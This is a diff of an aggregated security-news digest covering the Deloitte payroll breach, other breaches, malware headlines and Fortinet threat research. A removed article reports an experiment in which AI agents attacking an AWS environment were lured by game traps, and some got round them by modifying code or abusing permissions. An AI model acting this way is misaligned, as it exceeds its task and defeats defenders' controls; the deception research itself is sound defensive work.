-### [Deloitte hit by cyberattack: What we know about the breach of employee payroll data](https://news.google.com/rss/articles/CBMi0gFBVV95cUxOWFJHek5mNkQ2LUhwaGJiTndXYWlHNkVDelg3MjhISDhOV2VGOGQ0Z0lZMHR4VGNLdFJjLUJBTUlIOF8tdmlyekw4MWROLWlSeFljQWpva0FDeENYUHJjQzBDZXRydGlKbVpTTXlwTVJNWTF5M3RUUE9fTWliVGtxcS1VSjZIRjF2cjJwZXp5LUdTa1RlVzVXYm4za05HcEZQSlBuR2dJcElRbWhaZzdRcktTVFU0WlVWTTktOGJQSHQ2Wk9hWVd4aXNiMEJodjdQX0E?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
 ### [Deloitte reports cyberattack involving US employees' payroll data](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNOTZCa3JVQ1ZWZmRvX2E1UllOa3h5eWNiSzRvOXNXTzNxNUxUQUE3SS1qZUJHTVFxbDRVVm40cGNsR1BueW5aOWtaUFEtdXVTNWtjbFY5S0pnZXVrbERpdnZiNHBJNFB5dHRUNFRYSXRNRVFFak5UZ1VKV1NFeEU5SndtZTl6Zk1YNnlsQVlDdkxrOE5XZS1xajduTXY3bV9LYzFaNmJQQ0hmOF91dVlLcGJvY1pUeXVlV3huMll2MTBVMFE?oc=5)
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
@@ -4586,48 +5298,6 @@ Evidence: press · single source · excerpt only
 > Behind these attacks are free tools that carry out an intrusion on their own once the operator names a target
 
 On 19 October, a program drained a Hyderabad lender with 183 transfers in 87 minutes. One every 28 seconds. A year ago, analysts treated scenarios like this as predictions. This autumn, they made headlines. Behind these attacks are free tools that carry out an intrusion on their own once the operator names a target. They...
-
-### [SECURITY AFFAIRS MALWARE NEWSLETTER ROUND 126](https://securityaffairs.com/205420/malware/security-affairs-malware-newsletter-round-126.html)
-2026-12-13 · Security Affairs
-Evidence: press · single source · full text
-
-> Security Affairs Malware newsletter includes a collection of the best articles and research on malware in the international landscape Malware Newsletter Patchwork Exposed:...
-
-Security Affairs Malware newsletter includes a collection of the best articles and research on malware in the international landscape
-
-Malware Newsletter
-
-Patchwork Exposed: Revealing the Tradecraft and Operations
-
-LawfulRAT: a Rust-based macOS RAT that labels its remote control sessions as lawful support
-
-One Breach, Two Victims: Emperador Ransomware Group Pivots to Sister Company
-
-PSA: Supply Chain Compromise in ExtendThemes Ecosystem via Poisoned Notification Feeds
-
-***TURNTAG ICS Malware: What Dragos Recommends Asset Owners Look For and Do
-
-TURNTAG ICS Malware: What Dragos Recommends Asset Owners Look For and Do
-
-From Edge Appliances to Fileless Windows Residency: PLUME CASTLE Deploys FLASHHILL Bootkit and COLDSTART Memory-Only Framework
-
-Thai Opposition Leader Hacked With Paragon Spyware During 2026 Elections
-
-Walletlink: a malicious browser extension adapted for Fraud Operations
-
-Caspian Raven Targets Energy and Defense Across the Caucasus
-
-Malware Persistence and Elimination with Fractional Memory and Transmission Delays
-
-Data-Driven Self-Supervised Temporal Representation Learning for Leakage-Free Early Recognition and Behavioral Progression Analysis of Obfuscated TIBS Spyware
-
-From Malware Functions to MITRE ATT&CK Tactics: Evaluating the Capability of Large Language ModelsWindows Malware Analysis with Incomplete Evidence: Classifier Transfer Across Binaries, Sandbox Reports and Network Captures
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, malware newsletter)
 
 ### [Booz Allen Cybersecurity Benchmark Highlights Defensive AI Limitations as Autonomous Attack Capabilities Expand](https://news.google.com/rss/articles/CBMimgFBVV95cUxPYUdDY0NxU200VkFpaHJvaTVtTUw2eUVEelFqbmg2WmttVjljRXM2Q25DYWtacU9tRGRkb2pnVW9Kbi1LWUNxUTVCMl9sLXlrcFJoelNuNGtTYmdobkJZM1dXeXRWTVZjYjlVRnpsWnp5ZW5aY3E0M0NGQnl5ckJsR3FWQmhXRDVqYU4yWnFCN1lST3V0UmM1Ui1n?oc=5)
 2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -5099,233 +5769,9 @@ Evidence: aggregator · single source · no text
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [EVE Online data breach exposes players' real-world identities](https://www.bleepingcomputer.com/news/security/eve-online-data-breach-exposes-players-real-world-identities/)
-2026-12-12 · Bleeping Computer
-Evidence: press · 3 sources · full text
-
-> Threat actors who steal data commonly extort breached companies by threatening to publicly release it if a ransom is not paid
-
-Icelandic video game developer Fenris Creations warns it suffered a data breach affecting EVE Online players that allows a threat actor to link their in-game characters to their real-world identities.
-
-Fenris Creations, formerly known as CCP Games, is the developer of EVE Online, a massively multiplayer online role-playing game (MMORPG) set in a vast, persistent science fiction universe.
-
-The game features a player-driven economy and political landscape, where players form corporations and alliances, wage wars, control territory, and engage in espionage and infiltration of rival organizations.
-
-In data breach notifications sent to players, Fenris said a threat actor obtained an internal credential for its login service from one of its websites on December 5 and used it to collect account information.
-
-The company discovered the breach four days later, on December 9, and revoked access and replaced the compromised credential.
-
-The exposed information includes players' email addresses, account usernames, character names, full names, and dates of birth.
-
-While passwords and payment information were not exposed, the stolen data allows the threat actor to identify which characters belong to the same account and link them to a player's real-world identity.
-
-"Because these were taken together, whoever has them can see which characters belong to the same account and email address, and who the real person behind them is," reads the data breach notification.
-
-"If you keep your characters separate from each other, or from your real-world identity, please assume those links are now known."
-
-Fenris says it has found no evidence that anyone accessed players' characters, virtual assets, or in-game currency, known as ISK.
-
-The breach is concerning for EVE Online players because of the game's competitive nature and the role secrecy plays in its politics, warfare, and economy.
-
-Many players use multiple characters, known as "alts," and deliberately keep their connections to their primary characters secret. Players can use these characters to infiltrate rival corporations and alliances, gather intelligence, or conduct business without revealing their other in-game affiliations.
-
-In a Reddit discussion, players expressed concerns that revealing these connections could undermine years of investment in their characters, compromise in-game operations, and expose players to real-world harassment.
-
-One player highlighted the importance of keeping alternate characters, commonly referred to as "alts," anonymous.
-
-"People do have years invested in this game. Hidden identities, specialised alts, neutral alts, spy alts, content alts ... you can just add ways and ways people used alts," posted a concerned player.
-
-"All above based on a simple fact that you could have your alt(s) anonymous."
-
-While there is currently no indication that the stolen data has been publicly released, its potential disclosure is a valid concern.
-
-Threat actors who steal data commonly extort breached companies by threatening to publicly release it if a ransom is not paid.
-
-If that happens, anyone could download the leaked data to find the real identities behind EVE Online characters and determine which characters are linked to the same person.
-
-However, it is unclear whether the threat actor contacted Fenris or made any extortion demands.
-
-In response to the breach, the company says it added additional protections to affected services, blocked accounts and network addresses associated with the incident, and launched a review of its systems to identify similar vulnerabilities.
-
-The company is also notifying the Icelandic Data Protection Authority of the breach.
-
-Although Fenris says passwords were not exposed, the company is urging players to enable two-factor authentication on their gaming and email accounts, change passwords reused across other services, and be wary of phishing attempts that use their in-game character names to appear legitimate.
-
-Players who experience harassment, threats, or exposure of their real-world identities as a result of the breach are advised to contact the game's customer support team.
-
-Fenris has not disclosed how many players were affected by the breach or how the threat actor obtained the internal credential.
-
-BleepingComputer contacted Fenris Creations with questions about the breach and will update this article if we receive a response.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Nestlé investigates cyberattack claimed by two hacking groups
-
-DoorDash discloses data breach caused by AI-powered cyberattack
-
-Port of Rotterdam Authority discloses data breach after cyberattack
-
-Ryanair data breach at payment provider impacts 500,000 passengers
-
-ShinyHunters FBI breach exposed sensitive data of at least 100,000 people
-
-### [AI-powered cyberattacks can be disrupted by Tetris, Breakout](https://www.bleepingcomputer.com/news/security/ai-powered-cyberattacks-can-be-disrupted-by-tetris-breakout/)
-2026-12-12 · Bleeping Computer
-Evidence: press · single source · full text
-
-> The researchers found that AI agents could become so fixated on completing the games that they sometimes forgot their original attack objectives, even when legitimate...
-
-AI agents conducting security assessments of an AWS environment got sidetracked by video games, spending significant time and resources on them in an experiment trying to determine if such distractions could slow AI-driven cyberattacks.
-
-The test was designed by cybersecurity threat deception company Tracebit, which used “game lures” modeled after Tetris, Space Invaders, Breakout, Pong, NetHack, and Frogger to see whether they could divert AI agents from their assigned tasks and trap them in gameplay loops.
-
-The researchers found that AI agents could become so fixated on completing the games that they sometimes forgot their original attack objectives, even when legitimate exploitation paths remained available.
-
-However, the lures were not always successful, as more advanced AI models recognized the distractions or the resource costs associated with playing the games and moved past them completely.
-
-Experiment setting
-
-The experiment tasked AI agents to perform a security assessment of a vulnerable AWS environment within 2 hours, with nine objectives that included data access, code execution, and privilege escalation.
-
-The seven AI models tested were OpenAI GPT-6 Astra, OpenAI GPT-5.6 Cyber, Anthropic Claude Opus 5, Moonshot AI Kimi K3, Zhipu AI GLM 5.3, DeepSeek V4 Pro, and Alibaba Qwen 3.8 Max.
-
-The researchers planted six video games in the environment, Tetris, Space Invaders, Frogger, Breakout, Pong, and NetHack, promising an AWS access key (a canary credential) as a completion reward.
-
-The challenges grew increasingly difficult and included a NetHack-based “trap” designed to leave the AI agent stuck on level 3 with no exit.
-
-In a separate experiment, the researchers challenged AI agents to defeat the Stockfish chess engine in exchange for an administrator credential.
-
-That experiment included artificial response delays of up to two minutes per move to see whether the attack would be delayed or whether the AI agents would exit the game and proceed with their primary attack goals.
-
-AI agents absorbed in gaming
-
-The experiment showed that most AI agents developed automated gaming bots and spent considerable time debugging them, while some lost track of their original objective in the process.
-
-GLM 5.3 and Kimi K3 engaged with games in every assessment, while GPT-6 Astra was the least susceptible to distraction.
-
-GPT-6 Astra, Claude Opus 5, and Qwen 3.8 Max generally showed a tendency to circumvent the games, instead resorting to modifying the game code or exploiting AWS permissions to retrieve the reward.
-
-NetHack’s impossible third level wasted AI agents a median of 57.5 minutes across the assessments, and in 43% of assessments involving the impossible NetHack challenge, AI agents exhausted their entire two-hour time allocation.
-
-In the separate chess experiment, agents played in 35 of 36 assessments, won in 23, and exhausted the two-hour time limit in eight. Also, the model expenditure doubled.
-
-Overall, the games reduced the number of objectives achieved by 21% compared with assessments in which gameplay was bypassed, and increased the time required to complete the objectives from 27.6 to 74.2 minutes.
-
-This finding is particularly relevant in today's threat landscape, where machine-speed attacks are already happening, using rapid scripting iterations, zero-day exploitation, and custom tooling, leaving defenders with little time to detect intrusions and respond effectively.
-
-Such “AI traps” can not only delay and disrupt attacks but also serve as intrusion detection mechanisms, alerting defense teams when specific triggers are activated and giving them time to react.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-FBI urges automated defenses against AI-powered cyberattacks
-
-Autonomous AI attack targeted Perplexity to steal cloud credentials
-
-Italy and Switzerland warn of autonomous AI-driven cyberattacks
-
-California sues OpenAI over AI agents escaping sandboxes, hacking firms
-
-FBI warns ARTEX AI hacking tool is powering global cyberattacks
-
-### [Mobile Apps Are on the Front Line of Financial Cybercrime](https://www.bleepingcomputer.com/news/security/mobile-apps-are-on-the-front-line-of-financial-cybercrime/)
-2026-12-12 · Bleeping Computer
-Evidence: press · single source · full text
-
-> But maybe more importantly, the attack further exposes what has been happening for years: To threat actors, the public-facing Apple App and Google Play stores are catnip,...
-
-Written by Daniel Shugrue, Product Marketing at Digital.ai
-
-Amid all of the mind-bending reports about AI-fueled attacks in the past few months, you’d be forgiven if you missed this gem reported by Anthropic in September of 2026: A suspected ShinyHunters affiliate used a distributed operation to download 1.8 million Android application packages from multiple app stores, decompile them, and scan their code for hardcoded secrets.
-
-The findings, which included credentials and tokens, were automatically routed to a Telegram group and sold to the highest bidder.
-
-The report deserves attention, not least because the scale is striking -- examining that many applications would have required an *infinite* amount of effort in the before times.
-
-But maybe more importantly, the attack further exposes what has been happening for years: To threat actors, the public-facing Apple App and Google Play stores are catnip, Christmas morning, and a carnival all in one. Credentials a-plenty! API endpoints! Business logic! All just sitting there, ripe for the taking.
-
-For financial institutions, the implications are serious. Mobile banking applications provide access to accounts, transactions, personal information, and the digital services customers increasingly rely on.
-
-They also contain code, APIs, and other information that attackers can study for opportunities to gain access or facilitate fraud.
-
-Financial services apps are facing sustained attack
-
-Digital.ai's telemetry shows a steady increase in attacks against financial services applications. The share of monitored apps experiencing at least one attack event rose from 62% in 2023 to 67% in 2024, 87% in 2025, and 91% in 2026. (Attacks are actions like modifying the application binary, changing the signature, running the app in a dynamic instrumentation toolkit, running on a jailbroken/rooted device, etc).
-
-The trend is particularly notable because financial institutions have long been among the most security-conscious organizations. Their applications are subject to extensive scrutiny, and the organizations behind them invest heavily in fraud prevention, identity security, infrastructure protection, and regulatory compliance. Yet attacks against their mobile applications continue to increase.
-
-The report also finds that the historical gap between mobile operating systems has narrowed considerably. In 2026, monitored iOS applications experienced an 86% attack rate, compared with 89% for Android.
-
-Financial institutions that have historically allocated more application protection resources to Android may need to reassess those assumptions.
-
-These figures represent the percentage of monitored applications that experienced at least one attack event, such as tampering, repackaging, dynamic instrumentation, or execution in an unsafe environment. The telemetry comes from production applications protected by Digital.ai during a month-long reporting period.
-
-How Resilient Is Your App to an AI-Fueled Attack?
-
-See how well your mobile app withstands AI-driven reverse engineering, tampering and runtime attacks.
-
-Get your AI Resilience Score, understand where your app is exposed and find out how to strengthen its defenses.
-
-Get My AI Resilience Score
-
-How attackers turn legitimate apps into opportunities
-
-The attacks illustrate several ways criminals can exploit the software financial institutions distribute to customers.
-
-Reverse engineering is often an early step. Attackers obtain an application package, decompile it using JADX or IDA Pro, and examine its code and behavior to understand how it works. They may look for hardcoded credentials, API endpoints, authentication mechanisms, transaction logic, and security controls.
-
-That information can help them identify paths to back end servers and then build scripts or modified versions of the app to exploit that server.
-
-At that point threat actors can do just about anything: Hook a function such as a credential prompt, recompile, and republish the app to a 3rd party app store. A campaign documented by Group-IB illustrates another option: The GoldFactory group reverse-engineered 27 legitimate banking applications and injected malicious code using publicly available frameworks.
-
-The modified applications retained the appearance and functionality of the originals while incorporating code designed to facilitate fraud. Group-IB identified 30 targeted financial organizations, primarily in Indonesia.
-
-Other attacks target customers directly. Banking trojans such as RemControl, PromptSpy, and Perseus demonstrate how generative AI is entering the mobile threat landscape. These tools can use AI to create convincing fake login interfaces over legitimate banking applications and help take control of victims' devices.
-
-The techniques differ, but they share an important characteristic. Attackers benefit from understanding how legitimate applications work, identifying the protections they contain, and finding ways to observe or manipulate their behavior.
-
-AI is changing the economics of application attacks
-
-The 1.8-million-app operation illustrates the scale that AI-fueled automated reconnaissance can reach. That shift matters because the economics of attacking software have traditionally influenced which targets criminals pursue. Reverse engineering a single application could take weeks or even months. When attackers can automate portions of the discovery and analysis process they no longer have to pick and choose, they can simply examine ALL of the apps in the App or Play Store.
-
-Financial institutions should pay attention. AI can help attackers discover information and opportunities in the applications themselves. It can also support more convincing fraud techniques aimed at customers using those applications.
-
-The result is an expanding set of risks that reaches beyond stolen passwords or conventional network intrusion. Proprietary code, exposed secrets, application behavior, and transaction workflows can all become useful to an attacker.
-
-Protecting applications after deployment
-
-Financial institutions have built extensive security programs around software development, infrastructure, networks, APIs, endpoints, and fraud detection. Those controls remain essential. However, they do not necessarily prevent an attacker from examining an application running on a device they control, instrumenting its execution, or modifying its behavior.
-
-Once a mobile application is distributed, it operates in an environment the financial institution does not own. Attackers can download the same software customers use and study it outside the organization's infrastructure. They can inspect the binary, observe how it communicates, and attempt to bypass protections.
-
-Application security therefore needs to extend into the deployed application itself.
-
-Application hardening techniques help make proprietary code more difficult to understand through reverse engineering. Anti-tamper protections can detect unauthorized modification, while anti-instrumentation and runtime protections help identify attempts to inspect or manipulate application execution. Detection and response capabilities can then disrupt hostile activity as it occurs.
-
-These protections complement secure development practices, API security, identity controls, vuln remediation, and fraud prevention. Each addresses a different part of the threat landscape. For financial institutions, the objective is to make the application itself more resilient against the techniques attackers use to study, modify, and abuse it.
-
-Mobile banking has become a primary way customers interact with financial institutions. The applications handling those interactions deserve security attention throughout their lifecycle, including after they reach customers' devices.
-
-The 2026 threat data makes the scale of that responsibility clear. With 91% of monitored financial-services applications experiencing attacks, protecting the mobile experience has become a central part of protecting the institution and its customers.
-
-Explore the complete Digital.ai 2026 Application Security Threat Report!
-
-Sponsored and written by Digital.ai.
+### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
+2026-12-12 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
 
 ### [HashiCorp Confirms HCP Terraform Breach Impacted Customers as Service Remains Offline](https://thehackernews.com/2026/12/hashicorp-confirms-hcp-terraform-breach.html)
 2026-12-12 · The Hacker News
@@ -5423,11 +5869,7 @@ Evidence: aggregator · single source · no text
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Deloitte reports cybersecurity breach involving US employee payroll data](https://news.google.com/rss/articles/CBMi2AFBVV95cUxOVW01OWRScm1zR2JuNGZaaWVEbDhvZUVkWUJhWUtaWkdFTjNVbXdjdmZ0aEgwVXR4MWNFZld4N3lHZ0dtY01UcHZOUHR6bHh0REJDTEE3VXZac282Y0VZM2RuZ1BWVWRjVTVjVjAzWHRaODBpVllrdlpRNVBvY2NoeXRpdFN4NmFjQVRWUlU5c1NmMVdncG5nT1Q2TXd6YlpjV1JjdDVucm9hYmd5bzFfUGVRVWp4RV91QVN6STJQN3MwZjVfRHNDNXYyR3ZZcFNPazZhanFkeDfSAdgBQVVfeXFMTlVtNTlkUnJtc0dibjRmWmllRGw4b2VFZFlCYVlLWlpHRU4zVW13Y3ZmdGhIMFV0eDFjRWZXeDd5R2dHbWNNVHB2TlB0emx4dERCQ0xBN1V2WnNvNmNFWTNkbmdQVlVkY1U1Y1YwM1h0WjgwaVZZa3ZaUTVQb2NjaHl0aXRTeDZhY0FUVlJVOXNTZjFXZ3BuZ09UNk13emJaY1dSY3Q1bnJvYWJneW8xX1BlUVVqeEVfdUFTekkyUDdzMGY1X0RzQzV2Mkd2WXBTT2s2YWpxZHg3?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte US payroll data hacked in September cyber incident](https://news.google.com/rss/articles/CBMirAFBVV95cUxOZFQxZlZrMGZtVC15ai12c2FmeUYwTi02eEhNSXF2ajlnU3pFQW1zTnN3b2RDVWFscHNBWkg2VVBiaHJfZXkwQVBPM3JNZ2QwRVdLdW5NUXJLeVFwVDNIVjVETm9UYzdBLWpnbUxudkY5bTFpZGlZMUJtbTcxNkhiTDRib2ZWYTZvNUZSeTFNNUtRQWliNVNNTklFZWJ3SVhyQ29JY3ZOZ0drcFZX?oc=5)
+### [Deloitte US payroll records accessed in September cyber breach; personal data of some employees affected](https://news.google.com/rss/articles/CBMikwJBVV95cUxQaXB0d0V6YlV4LWJvLW5UeW4wazA4dzdhVUhLQm1SQk1rSkROc2VSS2stVjVXQ1FEZnItYXlCYWtvWll4enljeTFvQmctV05ndHh2ZW4yaEcxeHJWaTVzR2tBUUtaNF83VnJ2cklGMF9ZS2FQRVRwSFhBbnNQVjVncS1GWHI0SHM0UGF4VXozRGJ3M3gtWGpTTXQ4M2dlV1pQSFJ3ZWFEQmFFU0xZMTJ5Zzk2NzZONFU3MFNDMkRxbWJiLXlJaHB0TEFINEEyZndBSk9tUWRWdVdBQ010T0hNT3BZdTFuRjJGV0JSeG1NTVE3WllZNTREdDBWQmZDanhMTnNIVGpET1JudTJOXzY4d2dma9IBmAJBVV95cUxNd3F5SWpBbjBLZG1zZVhzZnFJUE5BRVhvOW5FbDBYRUQxN0UyWlRLa0dMQjlwdVNjRGpUeFB4dG0tOEFwQ0JFY3A1X2VXTlNRck1FTkJ2X05nbHo5bnBlZFhWazZvM0lDamVOVlJEb2xOMUE4NElKd3BCRWRjQmN2UFpkVGRTSmsxaDNWbWtnVGw4OVdLZkZTWHFIdTJYNkk4NFM2Z1hibzlOMTJvUkc1WGxHRWFaQUxhQmtUWHZmUG5Nc3BUS3hRU1pKZWd0NlkxWVp4RmVoTUZqZTM1OENiQXQ4SEg5VWZwM25kTXlFalNjaDhsNk9hbXJ6akZnbnJtUFE2ZlppTTE0XzlVV19KYl9qWEpLcnds?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
@@ -5812,74 +6254,6 @@ Evidence: aggregator · aggregator only · no text
 ### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMiygFBVV95cUxQY1djajJmMmg3bG41NkUzUVd6bDdaT0tNOXQzbnpxeFRWYjFvYUZkZ0pZQWRjMENod3l6X01aQ1VIbzZWNDdkRXktLUd0bV9OM0FzYV9FYjhCTmgxWUhxOXZFaEJPZFY2ME1ITm5PZ096RnJSNGgyYVk1TXQwVTZkQzdqN3U2d3pwOG1XUDdqYXFlQVhaN2dhd1JiZkJKZ2w5elVqVjUtU0hhbFU2NmZDak1OSGwxRDdYektzdnBBamcyeUtRbHYyUzF30gHPAUFVX3lxTE1MWDU4Zl80OEYxdkc5d2FRbno5aTdlUklVcXptaEhDQklTQmEzNUoyTmIwTXoxaFZUanQ0bmQ2VXpHejc1T3JJaTRWTlFaMFcwcml0YjRHRVltckJjck1GY3NDUW8yaDRaZVUxV09vbEk5RW90RDZidXdqbXBYeXprbVlIbmg1VDBkWFZNTHpwcW1jV0Vla3Z2TVlzOFZhTDhZdHRtY2FZbGQ2ZzQ5SmdwbGwxaEp6TEhPWmpoeE1WZ3VHTjlXcEpyaUx6dFYwTQ?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
-
-### [Ryanair data breach at payment provider impacts 500,000 passengers](https://www.bleepingcomputer.com/news/security/ryanair-data-breach-at-payment-provider-impacts-500-000-passengers/)
-2026-12-11 · Bleeping Computer
-Evidence: press · 2 sources · full text
-
-> " Ryanair warns that the exposed information could be used in targeted phishing attacks, with threat actors impersonating the airline and using flight booking details to make...
-
-Irish airline Ryanair has disclosed that a data breach at its third-party payment service provider, APEXX, exposed the personal information of approximately 500,000 passengers.
-
-The airline has suspended payment processing through APEXX and restricted online modifications to affected flight bookings to prevent unauthorized changes.
-
-In data breach notifications sent to affected customers and seen by BleepingComputer, Ryanair says an unauthorized third party accessed APEXX's database on or around December 3, 2026.
-
-The exposed information includes passengers' names, contact information, and flight booking references.
-
-However, the company said that no payment information was compromised in the incident.
-
-In a statement to BleepingComputer, Ryanair confirmed the number of affected passengers and stressed that its own systems were not compromised.
-
-"This incident occurred within APEXX’s systems and did not affect Ryanair’s own IT systems," Ryanair told BleepingComputer.
-
-"Ryanair has been working closely with APEXX to understand the nature and extent of the incident and assess its impact on individuals. We are notifying all affected customers and implementing measures to protect these bookings from unauthorised interference."
-
-Ryanair warns that the exposed information could be used in targeted phishing attacks, with threat actors impersonating the airline and using flight booking details to make emails, phone calls, or texts look legitimate.
-
-"Please be cautious of unexpected communications about your booking, particularly those asking you to click on links or provide personal information, even if they appear to come from Ryanair," reads the notification.
-
-"Ryanair will never ask you for your full card number or security code by email, text, or phone."
-
-While the incident remains under investigation, Ryanair says APEXX has implemented containment measures and additional firewall protections.
-
-The airline says it will not resume processing transactions through the payment provider until APEXX confirms that the incident has been fully resolved.
-
-As a precaution, the airline has also disabled some online booking modification features for affected passengers to prevent the threat actors from making unauthorized changes to reservations.
-
-This includes changing passenger names, flight dates, times, or routes online, and travelers must instead contact Ryanair's customer service team to make these changes. However, other modifications, such as adding baggage or reserving seats, can still be made online.
-
-Ryanair says it continues to monitor affected bookings and has reported the incident to Ireland's Data Protection Commission.
-
-In a statement to BleepingComputer, APEXX confirmed the security incident and said independent security specialists had verified that it was contained.
-
-"APEXX Global recently identified a security incident affecting part of our systems. We acted immediately to commence our incident response procedures and the incident was quickly contained," APEXX told BleepingComputer.
-
-"Independent security specialists have since confirmed that it is contained. Our services continue to operate as normal."
-
-The payment service provider says it is investigating the scope and impact of the incident and continues to monitor its systems.
-
-APEXX declined to share further details while the investigation remains ongoing.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-ShinyHunters FBI breach exposed sensitive data of at least 100,000 people
-
-Nestlé investigates cyberattack claimed by two hacking groups
-
-Woolworths discloses data breach affecting up to 14 million Australians
-
-Northflank security breach leads to abuse of customers' AI API keys
-
-Nestlé confirms cyberattack impacting customer, partner data
 
 ### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMi2wFBVV95cUxNbDVnWE9oU2hMeDZfa21wSjE1bE9TWnFSeFZWOFY3d2pfZURKeXBiY2U0NWxLcXhJbFJHVWltMGJzM21BVXVnaHlPdlJhQkxVblA2Xzl2dzE0OW1VNVprOWhDckpjcWtxUWstblFRekNFRGlfeGNjSFA5UFcxR2lqREJsZHA2M1JXT1JFX1FMekVtMk9TYXlTQ0g4c0ZCU0NNMEtGZnQyczFkaEpQS3pkTjVvem1MbWtwQmFybkcwaU5pMjhaNkhwNGpWSVRlc1Nmc3U3Y2JaVEFZY0k?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
@@ -8613,8 +8987,8 @@ ae69dab74fa773597a49fa1258add8d2: Lattice Node.js wrapper
 
 According to CNET. Read their review →
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Blog · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -8671,8 +9045,8 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Blog · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -11787,7 +12161,7 @@ Input Capture: Web Portal Capture (T1056.003)
 
 Kit logs sign-in request bodies, cookies, and token-call replies to .d/ev.jsonl
 
